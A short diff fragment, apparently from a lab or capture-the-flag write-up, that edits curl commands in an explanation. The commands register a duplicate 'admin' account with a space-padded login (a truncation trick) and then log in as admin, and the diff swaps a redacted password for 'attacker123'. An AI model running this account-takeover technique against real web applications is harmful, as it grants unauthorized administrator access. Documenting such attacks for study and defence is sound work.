@@ -99,10 +99,10 @@ for pos in range(length):
 
 # Register duplicate admin with attacker password
 curl -X POST http://target/register -d \
-  'login=admin%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20x&password=<REDACTED>'
+  'login=admin%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20x&password=attacker123'
 
 # Login as admin with attacker password
-curl -X POST http://target/login -d 'login=admin&password=<REDACTED>'
+curl -X POST http://target/login -d 'login=admin&password=attacker123'
 ```
 
 **Why it works:**
